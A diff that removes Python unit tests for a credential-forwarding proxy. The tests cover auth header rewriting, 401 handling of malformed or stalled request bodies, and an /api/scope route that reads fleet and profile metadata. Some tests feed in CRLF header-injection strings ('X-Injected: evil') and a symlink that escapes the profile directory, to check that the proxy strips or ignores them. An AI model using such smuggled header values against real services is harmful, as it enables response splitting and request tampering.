-                request = urllib.request.Request(
-                    f"http://127.0.0.1:{self.proxy.server_port}{path}",
-                    headers={"Authorization": "Bearer external-secret", "Content-Type": "application/json"},
-                    data=json.dumps(body).encode(),
-                    method="POST",
-                )
-                with urllib.request.urlopen(request) as response:
-                    self.assertEqual(b"proxied", response.read())
-                self.assertEqual("Bearer internal-sentinel", self.received_authorization)
-
-    def test_allows_non_a2a_session_paths_and_headers(self):
-        self._seed_state_db_sessions(
-            [
-                ("sess-parent-123", None, "compression"),
-                ("20261022_120000_non_a2a_child", "sess-parent-123", None),
-            ]
-        )
-        for path, extra_headers, method, payload in (
-            ("/api/sessions?limit=1", {}, "GET", None),
-            ("/api/sessions/k8s-evt-123/chat", {}, "POST", b"{}"),
-            ("/api/sessions/20261022_120000_non_a2a_child/chat", {}, "POST", b"{}"),
-            ("/v1/chat/completions", {"X-Hermes-Session-Id": "sess-123"}, "POST", b"{}"),
-            (
-                "/v1/runs",
-                {"Content-Type": "application/json"},
-                "POST",
-                b'{"session_id": "20261022_120000_non_a2a_child", "input": "hi"}',
-            ),
-        ):
-            with self.subTest(path=path, headers=extra_headers):
-                self.received_authorization = ""
-                headers = {"Authorization": "Bearer external-secret", **extra_headers}
-                request = urllib.request.Request(
-                    f"http://127.0.0.1:{self.proxy.server_port}{path}",
-                    headers=headers,
-                    data=payload,
-                    method=method,
-                )
-                with urllib.request.urlopen(request) as response:
-                    self.assertEqual(b"proxied", response.read())
-                self.assertEqual("Bearer internal-sentinel", self.received_authorization)
-
-    def test_rejection_reaches_a_client_that_sent_a_body(self):
-        # Raw socket rather than urllib: the defect is at the transport, and a
-        # library that retries or re-raises would hide which of the two happened.
-        body = b"x" * _BODY_LARGER_THAN_SOCKET_BUFFERS
-        request = (
-            b"POST /v1/responses HTTP/1.1\r\n"
-            b"Host: 127.0.0.1\r\n"
-            b"Authorization: Bearer wrong\r\n"
-            b"Content-Type: application/json\r\n"
-            b"Content-Length: " + str(len(body)).encode() + b"\r\n\r\n" + body
-        )
-        received = b""
-        with socket.create_connection(
-            ("127.0.0.1", self.proxy.server_port), timeout=10
-        ) as client:
-            try:
-                client.sendall(request)
-                # Read after the close has landed rather than into the race, so a
-                # client quick enough off the mark cannot read the 401 out of the
-                # buffer before a reset would have discarded it.
-                time.sleep(_RESET_SETTLE_SECONDS)
-                while chunk := client.recv(65536):
-                    received += chunk
-            except OSError as exc:
-                self.fail(
-                    "the proxy abandoned the connection instead of delivering its 401, "
-                    f"which reads to a caller as a dead listener: {exc}"
-                )
-        self.assertIn(b"401", received.split(b"\r\n", 1)[0])
-        self.assertEqual("", self.received_authorization)
-
-    def _read_status_line(self, client):
-        """Return the proxy's status line, failing the test if it never sends one."""
-        received = b""
-        try:
-            while b"\r\n" not in received:
-                chunk = client.recv(65536)
-                if not chunk:
-                    break
-                received += chunk
-        except OSError as exc:
-            self.fail(
-                "the proxy abandoned the connection instead of responding, which "
-                f"reads to a caller as a dead listener: {exc}"
-            )
-        return received.split(b"\r\n", 1)[0]
-
-    def test_rejection_reaches_a_client_whose_body_cannot_be_framed(self):
-        # An unparseable Content-Length is one of the two shapes the drain
-        # declines. It still has to answer: the caller learns its key is wrong
-        # rather than that something ate the connection.
-        request = (
-            b"POST /v1/responses HTTP/1.1\r\n"
-            b"Host: 127.0.0.1\r\n"
-            b"Authorization: Bearer wrong\r\n"
-            b"Content-Length: not-a-number\r\n\r\n"
-        )
-        with socket.create_connection(
-            ("127.0.0.1", self.proxy.server_port), timeout=10
-        ) as client:
-            client.sendall(request)
-            time.sleep(_RESET_SETTLE_SECONDS)
-            status = self._read_status_line(client)
-        self.assertIn(b"401", status)
-        self.assertEqual("", self.received_authorization)
-
-    def test_rejection_reaches_a_client_that_sent_a_chunked_body(self):
-        # The other declined shape. The handler cannot know how much to read
-        # without decoding the chunking, so it does not try.
-        request = (
-            b"POST /v1/responses HTTP/1.1\r\n"
-            b"Host: 127.0.0.1\r\n"
-            b"Authorization: Bearer wrong\r\n"
-            b"Transfer-Encoding: chunked\r\n\r\n"
-            b"4\r\nbody\r\n0\r\n\r\n"
-        )
-        with socket.create_connection(
-            ("127.0.0.1", self.proxy.server_port), timeout=10
-        ) as client:
-            client.sendall(request)
-            time.sleep(_RESET_SETTLE_SECONDS)
-            status = self._read_status_line(client)
-        self.assertIn(b"401", status)
-        self.assertEqual("", self.received_authorization)
-
-    def test_rejection_reaches_a_client_that_closed_mid_body(self):
-        # Announce a body, send a fraction of it, then half-close. The drain
-        # reads to EOF and stops rather than blocking on bytes that will never
-        # arrive.
-        partial = b"x" * 1024
-        request = (
-            b"POST /v1/responses HTTP/1.1\r\n"
-            b"Host: 127.0.0.1\r\n"
-            b"Authorization: Bearer wrong\r\n"
-            b"Content-Length: " + str(_ANNOUNCED_BODY_NEVER_SENT).encode() + b"\r\n\r\n"
-        ) + partial
-        with socket.create_connection(
-            ("127.0.0.1", self.proxy.server_port), timeout=10
-        ) as client:
-            client.sendall(request)
-            client.shutdown(socket.SHUT_WR)
-            status = self._read_status_line(client)
-        self.assertIn(b"401", status)
-        self.assertEqual("", self.received_authorization)
-
-    def test_drain_deadline_releases_a_client_that_stalls_mid_body(self):
-        # Same as above but without the close: the client announces a body,
-        # sends a fraction, and then holds the connection open saying nothing.
-        # Without the deadline the handler waits on it indefinitely, so this
-        # asserts both that the refusal arrives and that it waited for the
-        # deadline to deliver it.
-        partial = b"x" * 1024
-        request = (
-            b"POST /v1/responses HTTP/1.1\r\n"
-            b"Host: 127.0.0.1\r\n"
-            b"Authorization: Bearer wrong\r\n"
-            b"Content-Length: " + str(_ANNOUNCED_BODY_NEVER_SENT).encode() + b"\r\n\r\n"
-        ) + partial
-        with mock.patch.object(
-            credential_proxy,
-            "AGENT_API_DRAIN_TIMEOUT_SECONDS",
-            _SHORT_DRAIN_TIMEOUT_SECONDS,
-        ):
-            with socket.create_connection(
-                ("127.0.0.1", self.proxy.server_port),
-                timeout=_STALLED_CLIENT_READ_TIMEOUT_SECONDS,
-            ) as client:
-                # The clock starts before the request leaves, not after. The
-                # server's drain window opens once it has read the partial body,
-                # and that can happen before sendall returns to this thread: the
-                # bytes reach the kernel inside sendall, and the server thread can
-                # wake, parse, and block in its timed read first. A clock started
-                # here precedes the bytes leaving this socket, so elapsed brackets
-                # whatever window the server enforced. Started after sendall it
-                # could sit inside that window, and a loaded runner read 0.2495
-                # against the 0.25 deadline (#1740).
-                started = time.monotonic()
-                client.sendall(request)
-                status = self._read_status_line(client)
-                elapsed = time.monotonic() - started
-        self.assertIn(b"401", status)
-        self.assertGreaterEqual(elapsed, _SHORT_DRAIN_TIMEOUT_SECONDS)
-        self.assertEqual("", self.received_authorization)
-
-    def test_sanitizes_crlf_in_forwarded_headers(self):
-        dirty = "value\r\nX-Injected: evil"
-        self.assertEqual(
-            "valueX-Injected: evil",
-            AgentAPIProxyHandler._sanitize_header(dirty),
-        )
-        self.assertEqual("clean", AgentAPIProxyHandler._sanitize_header("clean"))
-
-    def test_proxy_strips_crlf_from_forwarded_response_headers(self):
-        body = b"proxied"
-
-        class FakeResponse:
-            status = 200
-            reason = "OK\r\nX-Status-Injected: evil"
-
-            def __init__(self):
-                self._pending = body
-
-            def getheaders(self):
-                return [
-                    ("Content-Length", str(len(body))),
-                    ("X-Test", "value\r\nX-Injected: evil"),
-                ]
-
-            def read(self, _amount=-1):
-                chunk, self._pending = self._pending, b""
-                return chunk
-
-            read1 = read
-
-        class FakeConnection:
-            def __init__(self, *_args, **_kwargs):
-                pass
-
-            def request(self, *_args, **_kwargs):
-                pass
-
-            def getresponse(self):
-                return FakeResponse()
-
-            def close(self):
-                pass
-
-# Patching http.client.HTTPConnection is global, so read the raw response
-        # over a socket instead of urllib (which would use the fake too).
-        with mock.patch(
-            "credential_proxy.http.client.HTTPConnection", FakeConnection
-        ):
-            with socket.create_connection(
-                ("127.0.0.1", self.proxy.server_port), timeout=10
-            ) as sock:
-                sock.sendall(
-                    b"GET /health HTTP/1.1\r\n"
-                    b"Host: 127.0.0.1\r\n"
-                    b"Authorization: Bearer external-secret\r\n"
-                    b"Connection: close\r\n\r\n"
-                )
-                raw = b""
-                while chunk := sock.recv(4096):
-                    raw += chunk
-
-        self.assertTrue(raw.endswith(body))
-        # The CRLF-carrying value is folded onto a single header line...
-        self.assertIn(b"X-Test: valueX-Injected: evil\r\n", raw)
-        # ...so nothing injected appears as its own header or in the status line.
-        self.assertNotIn(b"\r\nX-Injected:", raw)
-        self.assertNotIn(b"\r\nX-Status-Injected:", raw)
-
-    def test_streams_chunked_response_frames_before_upstream_finishes(self):
-        request = urllib.request.Request(
-            f"http://127.0.0.1:{self.proxy.server_port}/stream",
-            headers={"Authorization": "Bearer external-secret"},
-        )
-        with urllib.request.urlopen(request, timeout=5) as response:
-            first_line = response.readline()
-            self.assertEqual(b"event: run.started\n", first_line)
-            self.release_second_chunk.set()
-            rest = response.read()
-        self.assertTrue(self.second_chunk_released)
-        self.assertIn(b"event: done\n", rest)
-
-    def test_scope_route_requires_external_api_key(self):
-        request = urllib.request.Request(
-            f"http://127.0.0.1:{self.proxy.server_port}/api/scope",
-            headers={"Authorization": "Bearer wrong"},
-        )
-        with self.assertRaises(urllib.error.HTTPError) as raised:
-            urllib.request.urlopen(request)
-        self.assertEqual(401, raised.exception.code)
-        self.assertEqual("", self.received_authorization)
-
-    def test_scope_route_returns_empty_defaults_when_snapshot_is_missing_or_corrupt(self):
-        with mock.patch.dict(os.environ, {"EVENT_WATCHER_ENABLED": "false"}, clear=False):
-            request = urllib.request.Request(
-                f"http://127.0.0.1:{self.proxy.server_port}/api/scope",
-                headers={"Authorization": "Bearer external-secret"},
-            )
-            with urllib.request.urlopen(request) as response:
-                data = json.loads(response.read())
-        self.assertEqual("", self.received_authorization)
-        self.assertEqual("", data["resolved_at"])
-        self.assertEqual([], data["projects"])
-        self.assertEqual([], data["profile_identities"])
-        self.assertFalse(data["event_watcher"]["enabled"])
-
-        snapshot_path = Path(self.workspace_dir.name) / "fleet_scope.json"
-        snapshot_path.write_text("{not valid json", encoding="utf-8")
-        with mock.patch.dict(os.environ, {"EVENT_WATCHER_ENABLED": "false"}, clear=False):
-            with urllib.request.urlopen(request) as response:
-                corrupt_data = json.loads(response.read())
-        self.assertEqual([], corrupt_data["projects"])
-
-    def test_scope_route_reads_snapshot_profiles_and_event_watcher_metrics(self):
-        root = Path(self.workspace_dir.name)
-        (root / "fleet_scope.json").write_text(
-            json.dumps(
-                {
-                    "resolvedAt": "2026-11-26T06:00:00Z",
-                    "present": True,
-                    "boundary": True,
-                    "maxProjects": 100,
-                    "resolver": "explicit",
-                    "projects": [
-                        {
-                            "id": "proj-host",
-                            "via": ["management"],
-                            "outcome": "ok",
-                            "state": "in-scope",
-                            "clusters": 1,
-                        },
-                        {
-                            "id": "proj-denied",
-                            "via": ["explicit"],
-                            "outcome": "denied",
-                            "state": "in-scope",
-                            "clusters": None,
-                        },
-                    ],
-                    "containers": [],
-                    "profiles": {"cluster-proj-host-c1-us-central1": "proj-host"},
-                    "unmanaged": [],
-                }
-            ),
-            encoding="utf-8",
-        )
-        prof_ready = root / "profiles" / "cluster-proj-host-c1-us-central1"
-        prof_ready.mkdir(parents=True)
-        (prof_ready / "config.yaml").write_text(
-            "cluster_identity:\n  project: proj-host\n  cluster: c1\n  location: us-central1\n",
-            encoding="utf-8",
-        )
-        (prof_ready / "profile.yaml").write_text("name: cluster-proj-host-c1-us-central1\n", encoding="utf-8")
-        (prof_ready / "USER.md").write_text("# Cluster Agent Context\n", encoding="utf-8")
-
-        # Profile with USER.md but missing profile.yaml (not registered with Hermes) must report ready=False.
-        prof_unready = root / "profiles" / "cluster-proj-host-c2-us-east1"
-        prof_unready.mkdir(parents=True)
-        (prof_unready / "config.yaml").write_text(
-            "cluster_identity:\n  project: proj-host\n  cluster: c2\n  location: us-east1\n",
-            encoding="utf-8",
-        )
-        (prof_unready / "USER.md").write_text("# Unregistered skeleton\n", encoding="utf-8")
-
-        # Broken profile still present on disk with unparseable config.yaml must count as 1 active error.
-        prof_broken = root / "profiles" / "cluster-proj-host-c3-broken"
-        prof_broken.mkdir(parents=True)
-        (prof_broken / "config.yaml").write_text(":::not valid yaml\n", encoding="utf-8")
-
-        # Reserved profiles (platform, default, tse) are ignored even if they have config.yaml.
-        prof_reserved = root / "profiles" / "platform"
-        prof_reserved.mkdir(parents=True)
-        (prof_reserved / "config.yaml").write_text(
-            "cluster_identity:\n  project: proj-host\n  cluster: c1\n  location: us-central1\n",
-            encoding="utf-8",
-        )
-        (prof_reserved / "profile.yaml").write_text("name: platform\n", encoding="utf-8")
-        (prof_reserved / "USER.md").write_text("# Platform\n", encoding="utf-8")
-
-        filler_series = "".join(
-            f'k8s_event_watcher_events_seen_total{{cluster="c1",reason="BackOff_{i:05d}"}} 1\n'
-            for i in range(18000)
-        )
-        metrics_body = (
-            # Stale error for c2 (already recovered and present in cluster_up) and c4 (removed from disk)
-            # must be filtered out; only c3-broken (still on disk and unwatched) counts as active.
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-host-c2-us-east1"} 5\n'
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-host-c3-broken"} 3\n'
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-host-c4-removed"} 2\n'
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-host-c1-us-central1"} 0\n'
-            'k8s_event_watcher_cluster_up{cluster="c1",location="us-central1",project="proj-host"} 1\n'
-            'k8s_event_watcher_cluster_up{cluster="c2",location="us-east1",project="proj-host"} 0\n'
-            + filler_series
-            + "# HELP k8s_event_watcher_watch_set_ready ready\n"
-            + "# TYPE k8s_event_watcher_watch_set_ready gauge\n"
-            + "k8s_event_watcher_watch_set_ready 1\n"
-        ).encode("utf-8")
-        self.assertGreater(len(metrics_body), credential_proxy.AGENT_API_EVENT_WATCHER_MAX_METRICS_BYTES)
-
-        class MetricsHandler(BaseHTTPRequestHandler):
-            def do_GET(self):  # noqa: N802
-                self.send_response(200)
-                self.send_header("Content-Type", "text/plain")
-                self.send_header("Content-Length", str(len(metrics_body)))
-                self.end_headers()
-                self.wfile.write(metrics_body)
-
-            def log_message(self, _message, *_args):
-                return
-
-        metrics_srv = ThreadingHTTPServer(("127.0.0.1", 0), MetricsHandler)
-        threading.Thread(target=metrics_srv.serve_forever, daemon=True).start()
-        self.addCleanup(metrics_srv.server_close)
-        self.addCleanup(metrics_srv.shutdown)
-
-        with mock.patch.dict(
-            os.environ,
-            {
-                "EVENT_WATCHER_ENABLED": "true",
-                "EVENT_WATCHER_METRICS_PORT": str(metrics_srv.server_port),
-            },
-            clear=False,
-        ):
-            request = urllib.request.Request(
-                f"http://127.0.0.1:{self.proxy.server_port}/api/scope",
-                headers={"Authorization": "Bearer external-secret"},
-            )
-            with urllib.request.urlopen(request) as response:
-                data = json.loads(response.read())
-
-        self.assertEqual("", self.received_authorization)
-        self.assertEqual("2026-11-26T06:00:00Z", data["resolved_at"])
-        self.assertTrue(data["present"])
-        self.assertTrue(data["boundary"])
-        self.assertEqual(2, len(data["projects"]))
-        self.assertEqual(
-            [
-                {
-                    "profile": "cluster-proj-host-c1-us-central1",
-                    "project": "proj-host",
-                    "cluster": "c1",
-                    "location": "us-central1",
-                    "ready": True,
-                },
-                {
-                    "profile": "cluster-proj-host-c2-us-east1",
-                    "project": "proj-host",
-                    "cluster": "c2",
-                    "location": "us-east1",
-                    "ready": False,
-                },
-            ],
-            data["profile_identities"],
-        )
-        watcher = data["event_watcher"]
-        self.assertTrue(watcher["enabled"])
-        self.assertTrue(watcher["reachable"])
-        self.assertTrue(watcher["watch_set_ready"])
-        self.assertEqual(1, watcher["clusters_up"])
-        self.assertEqual(2, watcher["clusters_total"])
-        self.assertEqual(1, watcher["discovery_errors"])
-
-    def test_parse_event_watcher_metrics_counts_distinct_error_profiles_across_ticks(self):
-        # Cumulative rescan counter increments for one broken profile must count as 1 affected profile, not 7.
-        single_profile_text = (
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-a-c1-us-central1"} 7\n'
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-a-c2-us-east1"} 0\n'
-            "k8s_event_watcher_watch_set_ready 1\n"
-        )
-        single = credential_proxy.AgentAPIProxyHandler._parse_event_watcher_metrics(single_profile_text)
-        self.assertEqual(1, single["discovery_errors"])
-
-        # Multiple distinct profiles with multi-tick counts plus a duplicate sample line count distinct profiles only.
-        multi_profile_text = (
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-a-c1-us-central1"} 4\n'
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-a-c1-us-central1"} 5\n'
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-b-c2-us-west1"} 9\n'
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-c-c3-europe-west1"} 0\n'
-            "k8s_event_watcher_watch_set_ready 1\n"
-        )
-        multi = credential_proxy.AgentAPIProxyHandler._parse_event_watcher_metrics(multi_profile_text)
-        self.assertEqual(2, multi["discovery_errors"])
-
-    def test_parse_event_watcher_metrics_filters_recovered_and_removed_profiles(self):
-        # Transient skip that recovered (profile now maps to a watched cluster) and a profile
-        # later removed from disk must both drop to 0, while genuinely failing profiles stay counted.
-        identities = [
-            {
-                "profile": "cluster-proj-a-recovered-us-central1",
-                "project": "proj-a",
-                "cluster": "recovered",
-                "location": "us-central1",
-                "ready": True,
-            },
-            {
-                "profile": "cluster-proj-a-still-denied-us-east1",
-                "project": "proj-a",
-                "cluster": "still-denied",
-                "location": "us-east1",
-                "ready": True,
-            },
-        ]
-        present = {
-            "cluster-proj-a-recovered-us-central1",
-            "cluster-proj-a-still-denied-us-east1",
-        }
-
-        # Recovered + removed only => 0 active discovery errors.
-        stale_only_text = (
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-a-recovered-us-central1"} 1\n'
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-a-deleted-us-west1"} 4\n'
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="-"} 1\n'
-            'k8s_event_watcher_cluster_up{cluster="recovered",location="us-central1",project="proj-a"} 1\n'
-            "k8s_event_watcher_watch_set_ready 1\n"
-        )
-        stale_only = credential_proxy.AgentAPIProxyHandler._parse_event_watcher_metrics(
-            stale_only_text,
-            profile_identities=identities,
-            present_profiles=present,
-            profiles_dir_unreadable=False,
-        )
-        self.assertEqual(0, stale_only["discovery_errors"])
-
-        # Genuinely failing profile (valid identity on disk, still absent from cluster_up) stays 1.
-        still_failing_text = (
-            stale_only_text
-            + 'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-a-still-denied-us-east1"} 3\n'
-        )
-        still_failing = credential_proxy.AgentAPIProxyHandler._parse_event_watcher_metrics(
-            still_failing_text,
-            profile_identities=identities,
-            present_profiles=present,
-            profiles_dir_unreadable=False,
-        )
-        self.assertEqual(1, still_failing["discovery_errors"])
-
-        # Duplicate on-disk profile claiming an already-watched cluster remains counted as 1 active error
-        # (even if both profiles carry historical counter increments), and clears once the duplicate is removed.
-        dup_identities = [
-            *identities,
-            {
-                "profile": "cluster-proj-a-recovered-copy",
-                "project": "proj-a",
-                "cluster": "recovered",
-                "location": "us-central1",
-                "ready": True,
-            },
-        ]
-        dup_present = present | {"cluster-proj-a-recovered-copy"}
-        dup_text = (
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-a-recovered-us-central1"} 1\n'
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-a-recovered-copy"} 2\n'
-            'k8s_event_watcher_cluster_up{cluster="recovered",location="us-central1",project="proj-a"} 1\n'
-            "k8s_event_watcher_watch_set_ready 1\n"
-        )
-        dup_res = credential_proxy.AgentAPIProxyHandler._parse_event_watcher_metrics(
-            dup_text,
-            profile_identities=dup_identities,
-            present_profiles=dup_present,
-            profiles_dir_unreadable=False,
-        )
-        self.assertEqual(1, dup_res["discovery_errors"])
-
-        # Reserved "direct" profile directory is always refused by the watcher while present on disk.
-        direct_identities = [
-            {
-                "profile": "direct",
-                "project": "proj-a",
-                "cluster": "recovered",
-                "location": "us-central1",
-                "ready": True,
-            },
-        ]
-        direct_text = (
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="direct"} 2\n'
-            'k8s_event_watcher_cluster_up{cluster="recovered",location="us-central1",project="proj-a"} 1\n'
-            "k8s_event_watcher_watch_set_ready 1\n"
-        )
-        direct_res = credential_proxy.AgentAPIProxyHandler._parse_event_watcher_metrics(
-            direct_text,
-            profile_identities=direct_identities,
-            present_profiles={"direct"},
-            profiles_dir_unreadable=False,
-        )
-        self.assertEqual(1, direct_res["discovery_errors"])
-
-        # Unreadable profiles directory preserves the NoProfile ("-") discovery error.
-        unreadable_text = (
-            'k8s_event_watcher_cluster_discovery_errors_total{profile="-"} 1\n'
-            "k8s_event_watcher_watch_set_ready 1\n"
-        )
-        unreadable_res = credential_proxy.AgentAPIProxyHandler._parse_event_watcher_metrics(
-            unreadable_text,
-            profile_identities=[],
-            present_profiles=set(),
-            profiles_dir_unreadable=True,
-        )
-        self.assertEqual(1, unreadable_res["discovery_errors"])
-
-    def test_scope_route_clears_recovered_and_removed_discovery_errors_end_to_end(self):
-        root = Path(self.workspace_dir.name)
-        profiles_dir = root / "profiles"
-
-        recovered = profiles_dir / "cluster-proj-a-c1-us-central1"
-        recovered.mkdir(parents=True)
-        (recovered / "config.yaml").write_text(
-            "cluster_identity:\n  project: proj-a\n  cluster: c1\n  location: us-central1\n",
-            encoding="utf-8",
-        )
-        (recovered / "profile.yaml").write_text("name: cluster-proj-a-c1-us-central1\n", encoding="utf-8")
-        (recovered / "USER.md").write_text("# Cluster Agent\n", encoding="utf-8")
-
-        failing = profiles_dir / "cluster-proj-a-c2-us-east1"
-        failing.mkdir(parents=True)
-        (failing / "config.yaml").write_text(
-            "cluster_identity:\n  project: proj-a\n  cluster: c2\n  location: us-east1\n",
-            encoding="utf-8",
-        )
-        (failing / "profile.yaml").write_text("name: cluster-proj-a-c2-us-east1\n", encoding="utf-8")
-        (failing / "USER.md").write_text("# Cluster Agent\n", encoding="utf-8")
-
-        # c1 transiently failed then recovered (cluster_up=1); c3 was removed from disk; c2 is still failing.
-        metrics_state = {
-            "body": (
-                'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-a-c1-us-central1"} 1\n'
-                'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-a-c2-us-east1"} 2\n'
-                'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-a-c3-removed"} 1\n'
-                'k8s_event_watcher_cluster_up{cluster="c1",location="us-central1",project="proj-a"} 1\n'
-                "k8s_event_watcher_watch_set_ready 1\n"
-            ).encode("utf-8")
-        }
-
-        class MetricsHandler(BaseHTTPRequestHandler):
-            def do_GET(self):  # noqa: N802
-                body = metrics_state["body"]
-                self.send_response(200)
-                self.send_header("Content-Type", "text/plain")
-                self.send_header("Content-Length", str(len(body)))
-                self.end_headers()
-                self.wfile.write(body)
-
-            def log_message(self, _message, *_args):
-                return
-
-        metrics_srv = ThreadingHTTPServer(("127.0.0.1", 0), MetricsHandler)
-        threading.Thread(target=metrics_srv.serve_forever, daemon=True).start()
-        self.addCleanup(metrics_srv.server_close)
-        self.addCleanup(metrics_srv.shutdown)
-
-        env = {
-            "EVENT_WATCHER_ENABLED": "true",
-            "EVENT_WATCHER_METRICS_PORT": str(metrics_srv.server_port),
-        }
-        with mock.patch.dict(os.environ, env, clear=False):
-            req = urllib.request.Request(
-                f"http://127.0.0.1:{self.proxy.server_port}/api/scope",
-                headers={"Authorization": "Bearer external-secret"},
-            )
-            with urllib.request.urlopen(req) as resp:
-                first = json.loads(resp.read())
-            self.assertEqual(1, first["event_watcher"]["discovery_errors"])
-
-            # Once c2 also recovers (now in cluster_up) while all cumulative counters stay >= 1,
-            # /api/scope reports 0 active discovery errors without a watcher pod restart.
-            metrics_state["body"] = (
-                'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-a-c1-us-central1"} 1\n'
-                'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-a-c2-us-east1"} 2\n'
-                'k8s_event_watcher_cluster_discovery_errors_total{profile="cluster-proj-a-c3-removed"} 1\n'
-                'k8s_event_watcher_cluster_up{cluster="c1",location="us-central1",project="proj-a"} 1\n'
-                'k8s_event_watcher_cluster_up{cluster="c2",location="us-east1",project="proj-a"} 1\n'
-                "k8s_event_watcher_watch_set_ready 1\n"
-            ).encode("utf-8")
-            with urllib.request.urlopen(req) as resp:
-                second = json.loads(resp.read())
-            self.assertEqual(0, second["event_watcher"]["discovery_errors"])
-
-    def test_scope_route_skips_unreadable_profile_and_coerces_bool_max_projects(self):
-        root = Path(self.workspace_dir.name)
-        (root / "fleet_scope.json").write_text(
-            json.dumps(
-                {
-                    "resolvedAt": "2026-11-26T06:00:00Z",
-                    "present": True,
-                    "boundary": True,
-                    "maxProjects": True,
-                    "projects": [{"id": "proj-host", "via": ["management"], "outcome": "ok", "state": "in-scope"}],
-                }
-            ),
-            encoding="utf-8",
-        )
-        good = root / "profiles" / "cluster-proj-host-good-us-central1"
-        good.mkdir(parents=True)
-        (good / "config.yaml").write_text(
-            "cluster_identity:\n  project: proj-host\n  cluster: good\n  location: us-central1\n",
-            encoding="utf-8",
-        )
-        (good / "profile.yaml").write_text("name: cluster-proj-host-good-us-central1\n", encoding="utf-8")
-        (good / "USER.md").write_text("# Cluster Agent\n", encoding="utf-8")
-
-        blocked = root / "profiles" / "cluster-proj-host-blocked-us-east1"
-        blocked.mkdir(parents=True)
-        blocked_cfg = blocked / "config.yaml"
-        blocked_cfg.write_text("cluster_identity:\n  project: proj-host\n", encoding="utf-8")
-
-        orig_is_file = Path.is_file
-
-        def flaky_is_file(self_path):
-            if self_path == blocked_cfg:
-                raise PermissionError("simulated EACCES on profile directory")
-            return orig_is_file(self_path)
-
-        with (
-            mock.patch.dict(os.environ, {"EVENT_WATCHER_ENABLED": "false"}, clear=False),
-            mock.patch.object(Path, "is_file", flaky_is_file),
-        ):
-            request = urllib.request.Request(
-                f"http://127.0.0.1:{self.proxy.server_port}/api/scope",
-                headers={"Authorization": "Bearer external-secret"},
-            )
-            with urllib.request.urlopen(request) as response:
-                data = json.loads(response.read())
-
-        self.assertEqual(0, data["max_projects"])
-        self.assertEqual(["cluster-proj-host-good-us-central1"], [p["profile"] for p in data["profile_identities"]])
-
-    def test_parse_cluster_identity_caches_by_stat_and_invalidates_on_change(self):
-        import yaml
-
-        root = Path(self.workspace_dir.name)
-        cfg = root / "cached-config.yaml"
-        cfg.write_text(
-            "cluster_identity:\n  project: proj-cache\n  cluster: c1\n  location: us-central1\n",
-            encoding="utf-8",
-        )
-        with credential_proxy._PROFILE_IDENTITY_CACHE_LOCK:
-            credential_proxy._PROFILE_IDENTITY_CACHE.clear()
-
-        with mock.patch.object(yaml, "load", wraps=yaml.load) as spy_load:
-            first = credential_proxy.AgentAPIProxyHandler._parse_cluster_identity(cfg, yaml)
-            second = credential_proxy.AgentAPIProxyHandler._parse_cluster_identity(cfg, yaml)
-            self.assertEqual({"project": "proj-cache", "cluster": "c1", "location": "us-central1"}, first)
-            self.assertEqual(first, second)
-            self.assertEqual(1, spy_load.call_count)
-
-            # Mutating content (size/mtime change) must invalidate the cache entry.
-            cfg.write_text(
-                "cluster_identity:\n  project: proj-cache\n  cluster: c1-updated\n  location: europe-west1\n",
-                encoding="utf-8",
-            )
-            third = credential_proxy.AgentAPIProxyHandler._parse_cluster_identity(cfg, yaml)
-            self.assertEqual({"project": "proj-cache", "cluster": "c1-updated", "location": "europe-west1"}, third)
-            self.assertEqual(2, spy_load.call_count)
-
-    def test_scope_route_skips_non_utf8_and_symlink_escape_profile_configs(self):
-        root = Path(self.workspace_dir.name)
-        profiles_dir = root / "profiles"
-
-        good_dir = profiles_dir / "cluster-proj-good-us-central1"
-        good_dir.mkdir(parents=True)
-        (good_dir / "config.yaml").write_text(
-            "cluster_identity:\n  project: proj-good\n  cluster: good\n  location: us-central1\n",
-            encoding="utf-8",
-        )
-        (good_dir / "profile.yaml").write_text("name: good\n", encoding="utf-8")
-        (good_dir / "USER.md").write_text("# user\n", encoding="utf-8")
-
-        # Invalid UTF-8 bytes must be skipped rather than crashing GET /api/scope.
-        bad_utf8_dir = profiles_dir / "cluster-proj-bad-utf8-us-central1"
-        bad_utf8_dir.mkdir(parents=True)
-        (bad_utf8_dir / "config.yaml").write_bytes(b"\xff\xfe\x00invalid-utf8")
-
-        # Symlink escaping profiles_dir must be ignored by containment guard.
-        outside_file = root / "outside-config.yaml"
-        outside_file.write_text(
-            "cluster_identity:\n  project: proj-outside\n  cluster: leaked\n  location: us-east1\n",
-            encoding="utf-8",
-        )
-        escape_dir = profiles_dir / "cluster-proj-escape-us-east1"
-        escape_dir.mkdir(parents=True)
-        (escape_dir / "config.yaml").symlink_to(outside_file)
-
-        with mock.patch.dict(os.environ, {"EVENT_WATCHER_ENABLED": "false"}, clear=False):
-            request = urllib.request.Request(
-                f"http://127.0.0.1:{self.proxy.server_port}/api/scope",
-                headers={"Authorization": "Bearer external-secret"},
-            )
-            with urllib.request.urlopen(request) as response:
-                self.assertEqual(200, response.status)
-                data = json.loads(response.read())
-
-        self.assertEqual(
-            ["cluster-proj-good-us-central1"],
-            [p["profile"] for p in data["profile_identities"]],
-        )
 
 
 class PolicyTest(unittest.TestCase):
@@ -4210,5532 +2766,6 @@ class GitArgumentRefusalTest(unittest.TestCase):
